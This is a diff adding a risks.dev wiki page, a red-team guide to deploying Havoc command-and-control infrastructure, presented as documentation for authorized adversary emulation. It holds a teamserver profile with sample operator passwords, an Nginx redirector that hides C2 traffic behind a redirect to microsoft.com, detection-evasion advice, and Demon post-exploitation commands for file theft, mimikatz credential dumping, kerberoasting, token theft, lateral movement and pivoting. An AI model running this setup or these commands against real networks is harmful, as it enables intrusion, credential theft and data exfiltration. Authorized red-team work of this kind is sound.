@@ -1,0 +1,366 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Building Red Team C2 Infrastructure with Havoc | risks.dev</title>
+<meta name="description" content="Deploy and configure the Havoc C2 framework (teamserver, HTTPS/HTTP/SMB listeners, Nginx redirectors, and Demon agents) with malleable traffic profiles...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/building-red-team-c2-infrastructure-with-havoc">
+<meta property="og:title" content="Building Red Team C2 Infrastructure with Havoc | risks.dev">
+<meta property="og:description" content="Deploy and configure the Havoc C2 framework (teamserver, HTTPS/HTTP/SMB listeners, Nginx redirectors, and Demon agents) with malleable traffic profiles...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/building-red-team-c2-infrastructure-with-havoc">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/red-teaming">Red teaming</a></nav>
+<h1>Building Red Team C2 Infrastructure with Havoc</h1>
+<p class="lead">Deploy and configure the Havoc C2 framework (teamserver, HTTPS/HTTP/SMB listeners, Nginx redirectors, and Demon agents) with malleable traffic profiles and OPSEC-hardened infrastructure for authorized red team operations. Use when standing up or hardening Havoc C2 infrastructure for a written, authorized adversary emulation engagement.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-architecture">Architecture</a></li><li><a href="#s-step-1-install-havoc-teamserver">Step 1: Install Havoc Teamserver</a></li><li><a href="#s-step-2-configure-teamserver-profile">Step 2: Configure Teamserver Profile</a></li><li><a href="#s-step-3-start-teamserver">Step 3: Start Teamserver</a></li><li><a href="#s-step-4-configure-https-redirector">Step 4: Configure HTTPS Redirector</a></li><li><a href="#s-step-5-generate-demon-payload">Step 5: Generate Demon Payload</a></li><li><a href="#s-step-6-post-exploitation-with-demon">Step 6: Post-Exploitation with Demon</a></li><li><a href="#s-opsec-considerations">OPSEC Considerations</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-references">References</a></li></ul></details>
+<h2 id="s-overview">Overview</h2>
+<p>Havoc is a modern, open-source post-exploitation command and control (C2) framework created by C5pider. It provides a collaborative multi-operator interface similar to Cobalt Strike, featuring the Demon agent for Windows post-exploitation, customizable profiles for traffic malleable configurations, and support for HTTP/HTTPS/SMB listeners. This skill covers deploying production-grade Havoc C2 infrastructure with proper OPSEC considerations for authorized red team engagements.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When deploying or configuring building red team c2 infrastructure with havoc capabilities in your environment</li>
+<li>When establishing security controls aligned to compliance requirements</li>
+<li>When building or improving security architecture for this domain</li>
+<li>When conducting security assessments that require this implementation</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Ubuntu 22.04 LTS or Debian 11+ (for Teamserver)</li>
+<li>Kali Linux 2023+ (for Client)</li>
+<li>VPS providers: DigitalOcean, Linode, or AWS EC2 (minimum 2GB RAM, 2 vCPU)</li>
+<li>Domain name aged 30+ days with valid SSL certificate</li>
+<li>Written authorization for red team engagement</li>
+</ul>
+<h2 id="s-architecture">Architecture</h2>
+<pre tabindex="0"><code>┌──────────────────────────────────────────────────────────────┐
+│                    HAVOC C2 ARCHITECTURE                      │
+├──────────────────────────────────────────────────────────────┤
+│                                                               │
+│  ┌──────────┐     ┌──────────────┐     ┌──────────────────┐ │
+│  │  Havoc    │────▶│  HTTPS       │────▶│  Target Network  │ │
+│  │  Client   │     │  Redirector  │     │  (Demon Agent)   │ │
+│  │  (Kali)   │     │  (Nginx/CDN) │     │                  │ │
+│  └──────────┘     └──────────────┘     └──────────────────┘ │
+│       │                   │                                   │
+│       │           ┌──────────────┐                            │
+│       └──────────▶│  Havoc       │                            │
+│                   │  Teamserver  │                            │
+│                   │  (Ubuntu VPS)│                            │
+│                   │  Port 40056  │                            │
+│                   └──────────────┘                            │
+│                                                               │
+└──────────────────────────────────────────────────────────────┘</code></pre>
+<h2 id="s-step-1-install-havoc-teamserver">Step 1: Install Havoc Teamserver</h2>
+<pre tabindex="0"><code># Clone the Havoc repository
+git clone https://github.com/HavocFramework/Havoc.git
+cd Havoc
+
+# Install dependencies (Ubuntu 22.04)
+sudo apt update
+sudo apt install -y git build-essential apt-utils cmake libfontconfig1 \
+    libglu1-mesa-dev libgtest-dev libspdlog-dev libboost-all-dev \
+    libncurses5-dev libgdbm-dev libssl-dev libreadline-dev libffi-dev \
+    libsqlite3-dev libbz2-dev mesa-common-dev qtbase5-dev qtchooser \
+    qt5-qmake qtbase5-dev-tools libqt5websockets5 libqt5websockets5-dev \
+    qtdeclarative5-dev golang-go qtbase5-dev libqt5websockets5-dev \
+    python3-dev libboost-all-dev mingw-w64 nasm
+
+# Build the Teamserver
+cd teamserver
+go mod download golang.org/x/sys
+go mod download github.com/ugorji/go
+cd ..
+make ts-build
+
+# Build the Client
+make client-build</code></pre>
+<h2 id="s-step-2-configure-teamserver-profile">Step 2: Configure Teamserver Profile</h2>
+<p>Create the Havoc profile (<code>havoc.yaotl</code>):</p>
+<pre tabindex="0"><code>Teamserver {
+    Host = &quot;0.0.0.0&quot;
+    Port = 40056
+
+    Build {
+        Compiler64 = &quot;/usr/bin/x86_64-w64-mingw32-gcc&quot;
+        Compiler86 = &quot;/usr/bin/i686-w64-mingw32-gcc&quot;
+        Nasm = &quot;/usr/bin/nasm&quot;
+    }
+}
+
+Operators {
+    user &quot;operator1&quot; {
+        Password = &quot;Str0ngP@ssw0rd!&quot;
+    }
+    user &quot;operator2&quot; {
+        Password = &quot;An0th3rP@ss!&quot;
+    }
+}
+
+Listeners {
+    Http {
+        Name         = &quot;HTTPS Listener&quot;
+        Hosts        = [&quot;c2.yourdomain.com&quot;]
+        HostBind     = &quot;0.0.0.0&quot;
+        HostRotation = &quot;round-robin&quot;
+        PortBind     = 443
+        PortConn     = 443
+        Secure       = true
+        UserAgent    = &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36&quot;
+
+        Uris = [
+            &quot;/api/v2/auth&quot;,
+            &quot;/api/v2/status&quot;,
+            &quot;/content/images/gallery&quot;,
+        ]
+
+        Headers = [
+            &quot;X-Requested-With: XMLHttpRequest&quot;,
+            &quot;Content-Type: application/json&quot;,
+        ]
+
+        Response {
+            Headers = [
+                &quot;Content-Type: application/json&quot;,
+                &quot;Server: nginx/1.24.0&quot;,
+                &quot;X-Frame-Options: DENY&quot;,
+            ]
+        }
+    }
+}
+
+Demon {
+    Sleep  = 10
+    Jitter = 30
+
+    TrustXForwardedFor = false
+
+    Injection {
+        Spawn64 = &quot;C:\\Windows\\System32\\notepad.exe&quot;
+        Spawn32 = &quot;C:\\Windows\\SysWOW64\\notepad.exe&quot;
+    }
+}</code></pre>
+<h2 id="s-step-3-start-teamserver">Step 3: Start Teamserver</h2>
+<pre tabindex="0"><code># Start the Havoc Teamserver with the profile
+./havoc server --profile ./profiles/havoc.yaotl -v
+
+# Expected output:
+# [*] Havoc Framework [Version: 0.7]
+# [*] Teamserver started on: 0.0.0.0:40056
+# [*] HTTPS Listener started on: 0.0.0.0:443</code></pre>
+<h2 id="s-step-4-configure-https-redirector">Step 4: Configure HTTPS Redirector</h2>
+<p>Set up an Nginx reverse proxy on a separate VPS as a redirector:</p>
+<pre tabindex="0"><code># /etc/nginx/sites-available/c2-redirector
+server {
+    listen 443 ssl;
+    server_name c2.yourdomain.com;
+
+    ssl_certificate /etc/letsencrypt/live/c2.yourdomain.com/fullchain.pem;
+    ssl_certificate_key /etc/letsencrypt/live/c2.yourdomain.com/privkey.pem;
+
+    # Only forward traffic matching C2 URIs
+    location /api/v2/auth {
+        proxy_pass https://TEAMSERVER_IP:443;
+        proxy_ssl_verify off;
+        proxy_set_header Host $host;
+        proxy_set_header X-Forwarded-For $remote_addr;
+    }
+
+    location /api/v2/status {
+        proxy_pass https://TEAMSERVER_IP:443;
+        proxy_ssl_verify off;
+        proxy_set_header Host $host;
+    }
+
+    location /content/images/gallery {
+        proxy_pass https://TEAMSERVER_IP:443;
+        proxy_ssl_verify off;
+        proxy_set_header Host $host;
+    }
+
+    # Redirect all other traffic to legitimate site
+    location / {
+        return 301 https://www.microsoft.com;
+    }
+}</code></pre>
+<h2 id="s-step-5-generate-demon-payload">Step 5: Generate Demon Payload</h2>
+<pre tabindex="0"><code># Via the Havoc Client GUI:
+# Attack &gt; Payload
+# Agent: Demon
+# Listener: HTTPS Listener
+# Arch: x64
+# Format: Windows Exe / Windows Shellcode
+# Sleep Technique: WaitForSingleObjectEx (Ekko)
+# Spawn: C:\Windows\System32\notepad.exe
+
+# The generated Demon payload connects back through:
+# Target -&gt; Redirector (Nginx) -&gt; Teamserver</code></pre>
+<h2 id="s-step-6-post-exploitation-with-demon">Step 6: Post-Exploitation with Demon</h2>
+<p>Once a Demon session checks in, common post-exploitation commands:</p>
+<pre tabindex="0"><code># Session interaction
+demon&gt; whoami
+demon&gt; shell systeminfo
+demon&gt; shell ipconfig /all
+
+# Process listing
+demon&gt; proc list
+
+# File operations
+demon&gt; download C:\Users\target\Documents\sensitive.docx
+demon&gt; upload /tools/Rubeus.exe C:\Windows\Temp\r.exe
+
+# In-memory .NET execution (no disk touch)
+demon&gt; dotnet inline-execute /tools/Seatbelt.exe -group=all
+demon&gt; dotnet inline-execute /tools/SharpHound.exe -c All
+
+# Token manipulation
+demon&gt; token steal &lt;PID&gt;
+demon&gt; token make DOMAIN\user password
+
+# Credential access
+demon&gt; mimikatz sekurlsa::logonpasswords
+demon&gt; dotnet inline-execute /tools/Rubeus.exe kerberoast
+
+# Lateral movement
+demon&gt; jump psexec TARGET_HOST HTTPS_LISTENER
+demon&gt; jump winrm TARGET_HOST HTTPS_LISTENER
+
+# Pivoting
+demon&gt; socks start 1080
+demon&gt; rportfwd start 8080 TARGET_INTERNAL 80</code></pre>
+<h2 id="s-opsec-considerations">OPSEC Considerations</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Aspect</th>
+<th>Recommendation</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Domain Age</td>
+<td>Register domains 30+ days before engagement</td>
+</tr>
+<tr>
+<td>SSL Certificates</td>
+<td>Use Let&#39;s Encrypt or purchased certificates, never self-signed</td>
+</tr>
+<tr>
+<td>Categorization</td>
+<td>Submit domain to Bluecoat/Fortiguard for categorization</td>
+</tr>
+<tr>
+<td>Sleep/Jitter</td>
+<td>Minimum 10s sleep with 30%+ jitter for long-haul operations</td>
+</tr>
+<tr>
+<td>User-Agent</td>
+<td>Match target organization&#39;s common browser user-agent</td>
+</tr>
+<tr>
+<td>Kill Date</td>
+<td>Set payload expiration to engagement end date</td>
+</tr>
+<tr>
+<td>Infrastructure</td>
+<td>Separate teamserver, redirector, and phishing infrastructure</td>
+</tr>
+<tr>
+<td>Payload Format</td>
+<td>Use shellcode with custom loader instead of raw EXE</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Technique ID</th>
+<th>Name</th>
+<th>Phase</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1583.001</td>
+<td>Acquire Infrastructure: Domains</td>
+<td>Resource Development</td>
+</tr>
+<tr>
+<td>T1583.003</td>
+<td>Acquire Infrastructure: Virtual Private Server</td>
+<td>Resource Development</td>
+</tr>
+<tr>
+<td>T1587.001</td>
+<td>Develop Capabilities: Malware</td>
+<td>Resource Development</td>
+</tr>
+<tr>
+<td>T1071.001</td>
+<td>Application Layer Protocol: Web Protocols</td>
+<td>Command and Control</td>
+</tr>
+<tr>
+<td>T1573.002</td>
+<td>Encrypted Channel: Asymmetric Cryptography</td>
+<td>Command and Control</td>
+</tr>
+<tr>
+<td>T1090.002</td>
+<td>Proxy: External Proxy</td>
+<td>Command and Control</td>
+</tr>
+<tr>
+<td>T1105</td>
+<td>Ingress Tool Transfer</td>
+<td>Command and Control</td>
+</tr>
+<tr>
+<td>T1055</td>
+<td>Process Injection</td>
+<td>Defense Evasion</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-references">References</h2>
+<ul>
+<li>Havoc Framework GitHub: <a href="https://github.com/HavocFramework/Havoc" rel="nofollow noopener">https://github.com/HavocFramework/Havoc</a></li>
+<li>Havoc Wiki: <a href="https://github.com/HavocFramework/Havoc/blob/main/WIKI.MD" rel="nofollow noopener">https://github.com/HavocFramework/Havoc/blob/main/WIKI.MD</a></li>
+<li>RedTeamOps Havoc 101: <a href="https://github.com/WesleyWong420/RedTeamOps-Havoc-101" rel="nofollow noopener">https://github.com/WesleyWong420/RedTeamOps-Havoc-101</a></li>
+<li>Deploying Havoc C2 via Terraform: <a href="https://www.100daysofredteam.com/p/red-team-infrastructure-deploying-havoc-c2-via-terraform" rel="nofollow noopener">https://www.100daysofredteam.com/p/red-team-infrastructure-deploying-havoc-c2-via-terraform</a></li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/red-teaming">Red teaming</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>building-red-team-c2-infrastructure-with-havoc</code></li>
+<li>MITRE ATT&amp;CK: T1071.001, T1573.002, T1583.001, T1090.002, T1105, T1055</li>
+<li>NIST CSF: ID.RA-01, GV.OV-02, DE.AE-07</li>
+<li><a href="/skills/building-red-team-c2-infrastructure-with-havoc/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/operating-havoc-c2">Operating Havoc C2</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/operating-sliver-c2">Operating Sliver C2</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/building-c2-infrastructure-with-sliver-framework">Building C2 Infrastructure with Sliver Framework</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/analyzing-command-and-control-communication">Analyzing Command-and-Control Communication</a></li><li><a href="/wiki/guides/conducting-full-scope-red-team-engagement">Conducting Full-Scope Red Team Engagement</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
